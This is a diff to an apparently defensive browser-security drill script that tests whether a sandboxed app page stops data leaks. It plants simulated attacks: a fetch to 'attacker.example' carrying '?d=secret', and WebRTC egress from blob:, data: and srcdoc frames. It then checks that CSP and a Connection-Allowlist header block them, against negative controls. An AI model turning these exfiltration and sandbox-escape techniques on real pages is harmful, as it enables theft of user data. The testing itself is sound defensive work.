@@ -24,11 +24,17 @@
 //              SDK MessagePort (not CSP-governed — the control assertion)
 //   blocked  — WebRTC, by the `Connection-Allowlist` header: from a `blob:` page
 //              the frame moves itself to, and from a `srcdoc` child frame. Neither
-//              has the stub of `m3.html`, whose error is checked separately.
+//              has the stub of `m3.html`, whose error is checked separately. These
+//              start from a document without the policy of `m3.html`, because that
+//              policy stops the script of such a page before the header matters.
 //   blocked  — frame self-navigation to an EXTERNAL origin, by the same header.
-//   OBSERVED, NOT BLOCKED — the same attacks on an origin without that header,
-//              which is what a browser without it sees. They are the controls: if no
-//              packet arrives there, the drill has shown nothing and fails.
+//   blocked  — on an origin WITHOUT that header, which is what a browser that does
+//              not know it sees: a script in a `blob:` page, a `data:` page or a
+//              `srcdoc` frame, by the `script-src` of the built `m3.html`, and the
+//              bundler itself in a `srcdoc` frame, by its own refusal to start there.
+//   OBSERVED, NOT BLOCKED — self-navigation without the header, and the WebRTC
+//              attacks with neither the header nor that `script-src`. They are the
+//              controls: if nothing arrives there, the drill has shown nothing and fails.
 //   blocked  — R3-353: egress after a SAME-ORIGIN self-navigation. The policy is
 //              a property of the hardened ORIGIN (a Hosting header on `**`), not
 //              of one filename, so re-birthing the frame at another path there
@@ -88,13 +94,17 @@ if (!fs.existsSync(join(DIST, 'm3.html'))) {
 }
 
 const m3 = fs.readFileSync(join(DIST, 'm3.html'), 'utf8');
-/** `m3.html` verbatim + an inline reporter. Inline script is policy-permitted on
- *  purpose (parcel's import map needs `'unsafe-inline'`), so the attacks below
- *  run under the exact bytes production serves. */
-const probeDoc = (body) =>
-  m3.replace(
-    '</body>',
-    `<script>
+/** `m3.html` without its own policy. `[^>]*>` on purpose: parcel emits the built meta
+ *  WITHOUT a self-closing slash, so a `…\/>` pattern silently fails to strip it — and
+ *  a document that kept its own policy would make the drill assert nothing. (It did
+ *  exactly that on the first run; the negative control is what caught it.) */
+const m3WithoutMeta = m3.replace(/<meta\s+http-equiv="Content-Security-Policy"[^>]*>/i, '');
+
+/** A document of `html` verbatim that loads the script `__drill_<name>.js`. A file of this
+ *  origin, because the policy of `m3.html` allows no inline script but the document's own.
+ *  So the attacks below run under the exact policy that production serves. */
+const probeDoc = (name, html) => html.replace('</body>', `<script src="/__drill_${name}.js"></script></body>`);
+const probeScript = (body) => `
 const out = { violations: [], results: {} };
 document.addEventListener('securitypolicyviolation', (e) =>
   out.violations.push({ directive: e.effectiveDirective || e.violatedDirective, blocked: e.blockedURI }));
@@ -109,8 +119,7 @@ window.addEventListener('message', async (ev) => {
   await new Promise((r) => setTimeout(r, 600));
   window.parent.postMessage({ probe: out }, '*');
 });
-</script></body>`,
-  );
+`;
 
 const MAIN = `
   await record('fetchAttacker', () => fetch('https://attacker.example/x?d=secret').then((r) => r.status));
@@ -174,16 +183,31 @@ const RTC_ATTACK = `(async () => {
     await pc.setLocalDescription(await pc.createOffer());
     out.results.gathering = true;
   } catch (e) { out.results.error = String((e && e.message) || e); }
-  await new Promise((r) => setTimeout(r, 1500));
+  await new Promise((r) => setTimeout(r, 1000));
   window.top.postMessage({ probe: out }, '*');
 })();`;
-/** The same attack as a page of its own, as a literal for an inline script. */
-const RTC_PAGE = JSON.stringify(`<script>${RTC_ATTACK}</script>`).replace(/<\//g, '<\\/');
+/** The same attack as a page of its own, as a string literal. */
+const RTC_PAGE = JSON.stringify(`<script>${RTC_ATTACK}</script>`);
 const RTC_BLOB = `location.href = URL.createObjectURL(new Blob([${RTC_PAGE}], { type: 'text/html' }));`;
+const RTC_DATA = `location.href = 'data:text/html,' + encodeURIComponent(${RTC_PAGE});`;
 const RTC_SRCDOC = `
   const fr = document.createElement('iframe');
+  fr.onload = () => window.top.postMessage({ attacked: true }, '*');
   fr.srcdoc = ${RTC_PAGE}; document.body.appendChild(fr);
   await new Promise(() => {});
+`;
+/** The bundler as the attacker's script: this origin's own entry chunk is all that a
+ *  `srcdoc` frame may load, and whoever embeds the bundler can have it run code. */
+const BUNDLER_SRCDOC = `
+  const fr = document.createElement('iframe');
+  window.addEventListener('message', (e) => {
+    if (e.source === fr.contentWindow && e.data?.type === 'initialized') out.results.bundlerStarted = true;
+  });
+  const loaded = new Promise((r) => { fr.onload = r; });
+  fr.srcdoc = ${JSON.stringify(m3WithoutMeta.replace(/<script data-m3-webrtc-stub>[\s\S]*?<\/script>/, ''))};
+  document.body.appendChild(fr);
+  await loaded;
+  await new Promise((r) => setTimeout(r, 1000));
 `;
 // R3-353. The self-navigation the finding describes, in its first form:
 // `location.href = '/index.html'` — the frame re-births itself at a SAME-ORIGIN
@@ -201,9 +225,18 @@ const docs = {
   selfnav: SELF_NAV,
   rtcdirect: `${RTC_ATTACK} await new Promise(() => {});`,
   rtcblob: RTC_BLOB,
+  rtcdata: RTC_DATA,
   rtcsrcdoc: RTC_SRCDOC,
+  bundlersrcdoc: BUNDLER_SRCDOC,
 };
-for (const [name, body] of Object.entries(docs)) fs.writeFileSync(join(DIST, `__drill_${name}.html`), probeDoc(body));
+/** The attacks that also run from a document without the policy of `m3.html`. */
+const docsWithoutMeta = { rtcblobnometa: RTC_BLOB, rtcdatanometa: RTC_DATA, rtcsrcdocnometa: RTC_SRCDOC };
+for (const [name, body] of Object.entries(docs))
+  fs.writeFileSync(join(DIST, `__drill_${name}.html`), probeDoc(name, m3));
+for (const [name, body] of Object.entries(docsWithoutMeta))
+  fs.writeFileSync(join(DIST, `__drill_${name}.html`), probeDoc(name, m3WithoutMeta));
+for (const [name, body] of Object.entries({ ...docs, ...docsWithoutMeta }))
+  fs.writeFileSync(join(DIST, `__drill_${name}.js`), probeScript(body));
 
 /**
  * The document the self-navigation LANDS on — deliberately carrying **no meta
@@ -235,13 +268,7 @@ const LANDING_PROBE = [
   '</scr' + 'ipt>',
 ].join('\n');
 
-const landingDoc = m3
-  // `[^>]*>` on purpose: parcel emits the built meta WITHOUT a self-closing
-  // slash, so a `…\/>` pattern silently fails to strip it — and a landing
-  // document that kept its own policy would make this drill assert nothing.
-  // (It did exactly that on the first run; the negative control is what caught it.)
-  .replace(/<meta\s+http-equiv="Content-Security-Policy"[^>]*>/i, '')
-  .replace('</body>', LANDING_PROBE + '</body>');
+const landingDoc = m3WithoutMeta.replace('</body>', LANDING_PROBE + '</body>');
 
 fs.writeFileSync(join(DIST, '__drill_landing.html'), landingDoc);
 
@@ -260,7 +287,11 @@ f.onload = () => {
       : `try { f.contentWindow.postMessage('run', '*'); } catch (e) {}`
   }
 };
-window.addEventListener('message', (e) => { if (e.data && e.data.probe) window.__probe = e.data.probe; });
+window.addEventListener('message', (e) => {
+  if (e.data?.probe) window.__probe = e.data.probe;
+  if (e.data?.attacked) window.__attacked = true;
+  if (e.data?.type === 'initialized') window.__initialized = true;
+});
 document.body.appendChild(f);
 </script>`;
 
@@ -325,26 +356,23 @@ const makeServer = ({ csp, allowlist, spaDestination }) =>
     res.end(fs.readFileSync(file));
   });
 
-/** The policy the hardened origin serves — read out of the built document, so the
- *  drill can never test a policy the artifact does not actually carry. */
-const HARDENED_CSP = (/<meta\s+http-equiv="Content-Security-Policy"\s+content="([^"]*)"/i.exec(m3) || [])[1];
-if (!HARDENED_CSP) {
+/** A header that production sends on every path of the hardened origin, from the config
+ *  that sends it. The policy of `m3.html` itself is stricter and comes with the document. */
+const FIREBASE_JSON = join(dirname(fileURLToPath(import.meta.url)), '..', 'firebase.json');
+const m3Site = JSON.parse(fs.readFileSync(FIREBASE_JSON, 'utf8')).hosting.find((h) => h.site.endsWith('-m3'));
+const hardenedHeader = (key) => {
+  const value = m3Site?.headers.find((h) => h.source === '**')?.headers.find((h) => h.key === key)?.value;
+  if (value) return value;
+  console.error(`❌ firebase.json sends no ${key} on the hardened origin — nothing to drill`);
+  process.exit(2);
+};
+const HARDENED_CSP = hardenedHeader('Content-Security-Policy');
+const ALLOWLIST = hardenedHeader('Connection-Allowlist');
+if (m3WithoutMeta === m3) {
   console.error('❌ dist/m3.html carries no CSP meta — nothing to drill');
   process.exit(2);
 }
-
-/** The header production sends, from the config that sends it: it has no `<meta>`
- *  form to read out of the document. `DRILL_OMIT_ALLOWLIST=1` leaves it out, to see
- *  the drill fail. */
-const FIREBASE_JSON = join(dirname(fileURLToPath(import.meta.url)), '..', 'firebase.json');
-const m3Site = JSON.parse(fs.readFileSync(FIREBASE_JSON, 'utf8')).hosting.find((h) => h.site.endsWith('-m3'));
-const ALLOWLIST = m3Site?.headers
-  .find((h) => h.source === '**')
-  ?.headers.find((h) => h.key === 'Connection-Allowlist')?.value;
-if (!ALLOWLIST) {
-  console.error('❌ firebase.json sends no Connection-Allowlist on the hardened origin — nothing to drill');
-  process.exit(2);
-}
+// `DRILL_OMIT_ALLOWLIST=1` leaves the header out, to see the drill fail.
 const servedAllowlist = process.env.DRILL_OMIT_ALLOWLIST ? null : ALLOWLIST;
 
 let outsideRequests = 0;
@@ -389,10 +417,15 @@ const run = async (doc, { flags = '', port = false, wait, origin = PORT } = {}) 
   }
   const probe = await page.evaluate('window.__probe');
   const frames = page.frames().map((f) => f.url());
+  // The attack got as far as opening its page, whether or not a script ran in it.
+  const attacked = await page.evaluate('window.__attacked === true || window.__loads > 1');
+  const initialized = await page.evaluate('window.__initialized === true');
   await page.close();
   return {
     probe,
     frames,
+    attacked,
+    initialized,
     attackerRequests: requests.filter((u) => u.includes('attacker.example')),
     turnPackets: turnPackets - packetsBefore,
     outsideRequests: outsideRequests - outsideBefore,
@@ -405,10 +438,25 @@ const form = await run('form', { flags: 'allow-forms', wait: 'window.__probe !==
 const nav = await run('nav', { wait: 'new Promise((r) => setTimeout(() => r(true), 2000))' });
 const navNoAllowlist = await run('nav', { wait: 'window.__loads > 1', origin: NO_ALLOWLIST_PORT });
 const rtcDirect = await run('rtcdirect', { wait: 'window.__probe !== undefined' });
-const rtcBlob = await run('rtcblob', { wait: 'window.__probe !== undefined' });
-const rtcSrcdoc = await run('rtcsrcdoc', { wait: 'window.__probe !== undefined' });
-const rtcBlobControl = await run('rtcblob', { wait: 'window.__probe !== undefined', origin: NO_ALLOWLIST_PORT });
-const rtcSrcdocControl = await run('rtcsrcdoc', { wait: 'window.__probe !== undefined', origin: NO_ALLOWLIST_PORT });
+const PROBED = 'window.__probe !== undefined';
+// With the header, but from a document whose policy lets the attacker's script run.
+const rtcBlobHeader = await run('rtcblobnometa', { wait: PROBED });
+const rtcSrcdocHeader = await run('rtcsrcdocnometa', { wait: PROBED });
+// Without the header, from the real `m3.html`. No script should run, so nothing reports
+// back: wait for the attack to open its page, and then as long as a packet needs.
+const OPENED = `new Promise((r) => {
+  const poll = () => (window.__attacked || window.__loads > 1 ? setTimeout(() => r(true), 1500) : setTimeout(poll, 50));
+  poll();
+})`;
+const onOldBrowser = { origin: NO_ALLOWLIST_PORT };
+const rtcBlob = await run('rtcblob', { wait: OPENED, ...onOldBrowser });
+const rtcData = await run('rtcdata', { wait: OPENED, ...onOldBrowser });
+const rtcSrcdoc = await run('rtcsrcdoc', { wait: OPENED, ...onOldBrowser });
+const bundlerSrcdoc = await run('bundlersrcdoc', { wait: PROBED, ...onOldBrowser });
+// Without either.
+const rtcBlobControl = await run('rtcblobnometa', { wait: PROBED, ...onOldBrowser });
+const rtcDataControl = await run('rtcdatanometa', { wait: PROBED, ...onOldBrowser });
+const rtcSrcdocControl = await run('rtcsrcdocnometa', { wait: PROBED, ...onOldBrowser });
 // R3-353 — the SAME-ORIGIN self-navigation, run against BOTH origins. The
 // hardened one must contain the landing document; the baseline one must NOT.
 // Running the negative control matters as much as the positive: without it a
@@ -441,12 +489,18 @@ const baselineDocOnBaseline = await fetchPath(BASELINE_PORT, '/index.html');
 await browser.close();
 for (const [s] of servers) s.close();
 turn.close();
-for (const name of Object.keys(docs)) fs.rmSync(join(DIST, `__drill_${name}.html`), { force: true });
+for (const name of Object.keys({ ...docs, ...docsWithoutMeta }))
+  for (const ext of ['html', 'js']) fs.rmSync(join(DIST, `__drill_${name}.${ext}`), { force: true });
 fs.rmSync(join(DIST, '__drill_landing.html'), { force: true });
 
 const violated = (r, directive, needle) =>
   (r.probe?.violations ?? []).some((v) => v.directive === directive && v.blocked.includes(needle));
 const results = main.probe?.results ?? {};
+/** The attack ran on a page of this kind and got a real connection object, so "no packets"
+ *  can't mean "the probe never started". */
+const ranFrom = (r, protocol) => r.probe?.results?.page === protocol && r.probe.results.gathering === true;
+/** The attack opened its page, but no script reported from it and nothing arrived. */
+const refusedScript = (r) => r.attacked && r.probe === undefined && r.turnPackets === 0;
 const checks = [
   ['fetch to an attacker origin is CSP-blocked', violated(main, 'connect-src', 'attacker.example/x?d=secret')],
   ['XHR to an attacker origin is CSP-blocked', violated(main, 'connect-src', 'attacker.example/x')],
@@ -484,25 +538,39 @@ const checks = [
   ],
 
   // ── WebRTC ─────────────────────────────────────────────────────────────────
-  // `gathering` shows that the attack ran and got a real connection object, so
-  // "no packets" can't mean "the probe never started".
   [
     'an app that calls RTCPeerConnection gets the error that says what to do',
     /^WebRTC is not available to this app\./.test(rtcDirect.probe?.results?.error ?? ''),
   ],
   ['and no packet leaves', rtcDirect.turnPackets === 0],
   [
-    'no WebRTC packet leaves a `blob:` page that the frame moved itself to',
-    rtcBlob.probe?.results?.page === 'blob:' && rtcBlob.probe.results.gathering === true && rtcBlob.turnPackets === 0,
+    'with the header, no WebRTC packet leaves a `blob:` page that the frame moved itself to',
+    ranFrom(rtcBlobHeader, 'blob:') && rtcBlobHeader.turnPackets === 0,
   ],
   [
-    'no WebRTC packet leaves a `srcdoc` child frame',
-    rtcSrcdoc.probe?.results?.page === 'about:' &&
-      rtcSrcdoc.probe.results.gathering === true &&
-      rtcSrcdoc.turnPackets === 0,
+    'with the header, no WebRTC packet leaves a `srcdoc` child frame',
+    ranFrom(rtcSrcdocHeader, 'about:') && rtcSrcdocHeader.turnPackets === 0,
   ],
-  ['NEGATIVE CONTROL: without the header, packets leave the `blob:` page', rtcBlobControl.turnPackets > 0],
-  ['NEGATIVE CONTROL: without the header, packets leave the `srcdoc` frame', rtcSrcdocControl.turnPackets > 0],
+  ['without the header, a `blob:` page runs no script and sends no packet', refusedScript(rtcBlob)],
+  ['without the header, a `data:` page runs no script and sends no packet', refusedScript(rtcData)],
+  ['without the header, a `srcdoc` frame runs no script and sends no packet', refusedScript(rtcSrcdoc)],
+  ['the bundler starts in the document that the server sent', main.initialized],
+  [
+    'and does not start in a `srcdoc` frame, where the app would be its host',
+    bundlerSrcdoc.probe !== undefined && bundlerSrcdoc.probe.results.bundlerStarted === undefined,
+  ],
+  [
+    'NEGATIVE CONTROL: with neither, packets leave the `blob:` page',
+    ranFrom(rtcBlobControl, 'blob:') && rtcBlobControl.turnPackets > 0,
+  ],
+  [
+    'NEGATIVE CONTROL: with neither, packets leave the `data:` page',
+    ranFrom(rtcDataControl, 'data:') && rtcDataControl.turnPackets > 0,
+  ],
+  [
+    'NEGATIVE CONTROL: with neither, packets leave the `srcdoc` frame',
+    ranFrom(rtcSrcdocControl, 'about:') && rtcSrcdocControl.turnPackets > 0,
+  ],
 
   // ── R3-353: the containment survives a SAME-ORIGIN self-navigation ─────────
   // The finding: the M3 policy travelled with the birth URL, so re-birthing at
@@ -561,9 +629,14 @@ if (failed) {
         nav,
         navNoAllowlist,
         rtcDirect,
+        rtcBlobHeader,
+        rtcSrcdocHeader,
         rtcBlob,
+        rtcData,
         rtcSrcdoc,
+        bundlerSrcdoc,
         rtcBlobControl,
+        rtcDataControl,
         rtcSrcdocControl,
         selfNavHardened,
         selfNavBaseline,
